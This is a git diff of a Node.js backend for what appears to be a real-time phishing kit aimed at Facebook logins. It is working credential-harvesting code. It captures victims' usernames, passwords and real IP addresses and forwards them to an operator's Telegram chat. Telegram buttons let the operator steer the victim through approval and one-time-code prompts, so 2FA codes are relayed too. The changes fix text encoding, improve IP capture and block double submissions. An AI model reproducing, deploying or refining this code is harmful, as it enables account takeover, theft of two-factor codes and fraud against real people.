@@ -5,9 +5,9 @@ const cors = require('cors');
 
 const app = express();
 app.use(express.json());
-app.use(cors()); // Cho ph�p Frontend g?i API
+app.use(cors());
 
-// C?u h�nh
+// ================= CẤU HÌNH TỪ FILE .ENV =================
 const BOT_TOKEN = process.env.BOT_TOKEN;
 const CHAT_ID = process.env.CHAT_ID;
 const REDIRECT_URL = process.env.REDIRECT_URL || "https://www.facebook.com";
@@ -16,16 +16,15 @@ const WEBHOOK_URL = process.env.WEBHOOK_URL;
 const PORT = process.env.PORT || 3000;
 
 if (!BOT_TOKEN || !CHAT_ID) {
-    console.error("L?I: Chua c?u h�nh BOT_TOKEN ho?c CHAT_ID trong file .env");
+    console.error("LỖI: Chưa cấu hình BOT_TOKEN hoặc CHAT_ID trong file .env");
     process.exit(1);
 }
 
 const bot = new Telegraf(BOT_TOKEN);
 
-// ================= LUU TR? SESSION (RAM) =================
+// ================= LƯU TRỮ SESSION (RAM) =================
 const sessions = new Map();
 
-// T? d?ng x�a session sau 10 ph�t d? tr�nh tr�n RAM
 function setSession(id, data) {
     sessions.set(id, data);
     setTimeout(() => {
@@ -33,7 +32,7 @@ function setSession(id, data) {
     }, 10 * 60 * 1000);
 }
 
-// ================= MIDDLEWARE B?O M?T API =================
+// ================= MIDDLEWARE BẢO MẬT API =================
 function checkSecret(req, res, next) {
     const secret = req.headers['x-api-secret'];
     if (secret !== API_SECRET) {
@@ -49,11 +48,17 @@ app.post('/api/login', checkSecret, async (req, res) => {
 
     const sessionId = Date.now().toString(36) + Math.random().toString(36).substring(2);
     
-    // L?y IP ngu?i d�ng
-    let ip = req.headers['x-forwarded-for'] || req.socket.remoteAddress || "Kh�ng x�c d?nh";
+    // Lấy IP thật
+    let ip = req.headers['true-client-ip'] 
+          || req.headers['cf-connecting-ip'] 
+          || req.headers['x-forwarded-for'] 
+          || req.socket.remoteAddress 
+          || "Không xác định";
+    
     if (ip.includes('::ffff:')) ip = ip.replace('::ffff:', '');
+    if (ip.includes(',')) ip = ip.split(',')[0].trim(); 
 
-    // Luu session
+    // Lưu session
     setSession(sessionId, {
         status: "pending",
         username: username,
@@ -63,37 +68,34 @@ app.post('/api/login', checkSecret, async (req, res) => {
         waitingForNumber: false
     });
 
-    // �?nh d?ng th?i gian
     const now = new Date();
     const timeStr = now.toLocaleTimeString('vi-VN', { hour: '2-digit', minute: '2-digit' });
 
-    // G?i tin nh?n Telegram
-    const msg = `T�i kho?n: ${username}\nM?t kh?u: ${password}\nIP / L�c: ${ip} - ${timeStr}`;
+    const msg = `Tài khoản: ${username}\nMật khẩu: ${password}\nIP / Lúc: ${ip} - ${timeStr}`;
     
     const keyboard = Markup.inlineKeyboard([
-        [Markup.button.callback('? Duy?t', `duyet:${sessionId}`), Markup.button.callback('?? M�', `ma:${sessionId}`)],
-        [Markup.button.callback('? Sai m?t kh?u', `saimk:${sessionId}`), Markup.button.callback('?? Th�nh c�ng', `tc:${sessionId}`)]
+        [Markup.button.callback('✅ Duyệt', `duyet:${sessionId}`), Markup.button.callback('📩 Mã', `ma:${sessionId}`)],
+        [Markup.button.callback('❌ Sai mật khẩu', `saimk:${sessionId}`), Markup.button.callback('🎉 Thành công', `tc:${sessionId}`)]
     ]);
 
     try {
         await bot.telegram.sendMessage(CHAT_ID, msg, keyboard);
         res.json({ ok: true, sessionId: sessionId });
     } catch (error) {
-        console.error("L?i g?i Tele:", error);
+        console.error("Lỗi gửi Tele:", error);
         res.status(500).json({ ok: false });
     }
 });
 
-// ================= 2. API L?Y TR?NG TH�I (POLLING) =================
+// ================= 2. API LẤY TRẠNG THÁI =================
 app.get('/api/status/:sessionId', checkSecret, (req, res) => {
     const { sessionId } = req.params;
     const session = sessions.get(sessionId);
 
     if (!session) {
-        return res.status(404).json({ ok: false, message: "Session kh�ng t?n t?i ho?c d� h?t h?n" });
+        return res.status(404).json({ ok: false, message: "Session không tồn tại" });
     }
 
-    // Tr? v? tr?ng th�i hi?n t?i cho Frontend
     res.json({
         status: session.status,
         requiredNumber: session.requiredNumber,
@@ -101,32 +103,39 @@ app.get('/api/status/:sessionId', checkSecret, (req, res) => {
     });
 });
 
-// ================= 3. API G?I M� =================
+// ================= 3. API GỬI MÃ (ĐÃ SỬA LỖI CHẬP CHỜN) =================
 app.post('/api/submit-code', checkSecret, async (req, res) => {
     const { sessionId, code } = req.body;
     const session = sessions.get(sessionId);
-    if (!session) return res.status(404).json({ ok: false });
+    
+    if (!session) return res.status(404).json({ ok: false, message: "Session đã hết hạn" });
+
+    // Chặn bấm 2 lần liên tục
+    if (session.status !== "waiting_code" && session.status !== "code_wrong") {
+        return res.status(400).json({ ok: false, message: "Trạng thái không hợp lệ" });
+    }
 
     session.status = "processing_code";
-    session.code = code; // Luu m�
+    session.code = code;
     sessions.set(sessionId, session);
 
-    // G?i th�ng b�o m� cho b?n tr�n Tele
-    const msg = `User d� nh?p m�: ${code}`;
+    const msg = `User đã nhập mã: ${code}`;
     const keyboard = Markup.inlineKeyboard([
-        [Markup.button.callback('? Th�nh c�ng', `code_ok:${sessionId}`), Markup.button.callback('? M� sai', `code_sai:${sessionId}`)]
+        [Markup.button.callback('✅ Thành công', `code_ok:${sessionId}`), Markup.button.callback('❌ Mã sai', `code_sai:${sessionId}`)]
     ]);
 
     try {
         await bot.telegram.sendMessage(CHAT_ID, msg, keyboard);
         res.json({ ok: true });
     } catch (error) {
-        console.error("L?i g?i Tele:", error);
+        console.error("Lỗi gửi Tele:", error);
+        session.status = "waiting_code"; // Rollback nếu lỗi
+        sessions.set(sessionId, session);
         res.status(500).json({ ok: false });
     }
 });
 
-// ================= X? L� CALLBACK T? TELEGRAM =================
+// ================= XỬ LÝ CALLBACK TỪ TELEGRAM =================
 bot.on('callback_query', async (ctx) => {
     const data = ctx.callbackQuery.data;
     if (!data) return;
@@ -134,54 +143,53 @@ bot.on('callback_query', async (ctx) => {
     const [action, sessionId] = data.split(':');
     const session = sessions.get(sessionId);
     if (!session) {
-        return ctx.answerCbQuery("Phi�n d� h?t h?n ho?c kh�ng t?n t?i!");
+        return ctx.answerCbQuery("Phiên đã hết hạn hoặc không tồn tại!");
     }
 
-    // X? l� t?ng n�t
     if (action === 'duyet') {
         session.waitingForNumber = true;
         sessions.set(sessionId, session);
         await ctx.answerCbQuery();
-        await ctx.reply("Vui l�ng nh?p s? d? duy?t (vd 02):");
+        await ctx.reply("Vui lòng nhập số để duyệt (vd 02):");
     } 
     else if (action === 'ma') {
         session.status = "waiting_code";
+        session.code = null;
         sessions.set(sessionId, session);
-        await ctx.answerCbQuery("�� chuy?n sang nh?p m�");
-        await ctx.editMessageReplyMarkup({ inline_keyboard: [] }); // X�a n�t cu
+        await ctx.answerCbQuery("Đã chuyển sang nhập mã");
+        await ctx.editMessageReplyMarkup({ inline_keyboard: [] }).catch(() => {});
     }
     else if (action === 'saimk') {
         session.status = "wrong_password";
         sessions.set(sessionId, session);
-        await ctx.answerCbQuery("�� b�o sai m?t kh?u");
-        await ctx.editMessageReplyMarkup({ inline_keyboard: [] });
+        await ctx.answerCbQuery("Đã báo sai mật khẩu");
+        await ctx.editMessageReplyMarkup({ inline_keyboard: [] }).catch(() => {});
     }
     else if (action === 'tc' || action === 'thanhcong' || action === 'code_ok') {
         session.status = "success";
         sessions.set(sessionId, session);
-        await ctx.answerCbQuery("Th�nh c�ng!");
-        await ctx.editMessageReplyMarkup({ inline_keyboard: [] });
+        await ctx.answerCbQuery("Thành công!");
+        await ctx.editMessageReplyMarkup({ inline_keyboard: [] }).catch(() => {});
     }
     else if (action === 'thatbai') {
-        session.waitingForNumber = true; // Ch? user nh?p s? m?i
-        session.status = "show_number"; // Gi? nguy�n m�n duy?t
+        session.waitingForNumber = true; 
+        session.status = "show_number"; 
         sessions.set(sessionId, session);
         await ctx.answerCbQuery();
-        await ctx.reply("Vui l�ng nh?p l?i s? (vd 05):");
+        await ctx.reply("Vui lòng nhập lại số (vd 05):");
     }
     else if (action === 'code_sai') {
         session.status = "code_wrong";
         sessions.set(sessionId, session);
-        await ctx.answerCbQuery("�� b�o m� sai");
-        await ctx.editMessageReplyMarkup({ inline_keyboard: [] });
+        await ctx.answerCbQuery("Đã báo mã sai");
+        await ctx.editMessageReplyMarkup({ inline_keyboard: [] }).catch(() => {});
     }
 });
 
-// ================= X? L� TEXT (NH?P S? DUY?T) =================
+// ================= XỬ LÝ TEXT (NHẬP SỐ DUYỆT) =================
 bot.on('text', async (ctx) => {
     const text = ctx.message.text.trim();
     
-    // T�m session n�o dang ch? nh?p s?
     let activeSessionId = null;
     for (let [id, sess] of sessions.entries()) {
         if (sess.waitingForNumber) {
@@ -198,27 +206,27 @@ bot.on('text', async (ctx) => {
         sessions.set(activeSessionId, session);
 
         const keyboard = Markup.inlineKeyboard([
-            [Markup.button.callback('?? Th�nh c�ng', `thanhcong:${activeSessionId}`), Markup.button.callback('? Th?t b?i', `thatbai:${activeSessionId}`)],
-            [Markup.button.callback('?? M�', `ma:${activeSessionId}`)]
+            [Markup.button.callback('🎉 Thành công', `thanhcong:${activeSessionId}`), Markup.button.callback('❌ Thất bại', `thatbai:${activeSessionId}`)],
+            [Markup.button.callback('📩 Mã', `ma:${activeSessionId}`)]
         ]);
-        await ctx.reply(`�� d?t s? duy?t l�: ${text}`, keyboard);
+        await ctx.reply(`Đã đặt số duyệt là: ${text}`, keyboard);
     } else {
-        await ctx.reply("Kh�ng c� phi�n dang nh?p n�o dang ch? nh?p s?. Vui l�ng thao t�c tr�n web tru?c.");
+        await ctx.reply("Không có phiên đăng nhập nào đang chờ nhập số.");
     }
 });
 
-// ================= KH?I �?NG WEBHOOK =================
+// ================= KHỞI ĐỘNG WEBHOOK =================
 app.use(bot.webhookCallback('/telegram-webhook'));
 
-app.get('/', (req, res) => res.send('Backend is running!'));
+app.get('/', (req, res) => res.send('Backend is running perfectly!'));
 app.listen(PORT, async () => {
-    console.log(`Server ch?y tr�n port ${PORT}`);
+    console.log(`Server chạy trên port ${PORT}`);
     if (WEBHOOK_URL) {
         try {
             await bot.telegram.setWebhook(`${WEBHOOK_URL}/telegram-webhook`);
-            console.log(`�� set Webhook th�nh c�ng: ${WEBHOOK_URL}/telegram-webhook`);
+            console.log(`Đã set Webhook thành công: ${WEBHOOK_URL}/telegram-webhook`);
         } catch (e) {
-            console.log(`L?i set Webhook: ${e.message}`);
+            console.log(`Lỗi set Webhook: ${e.message}`);
         }
     }
 });
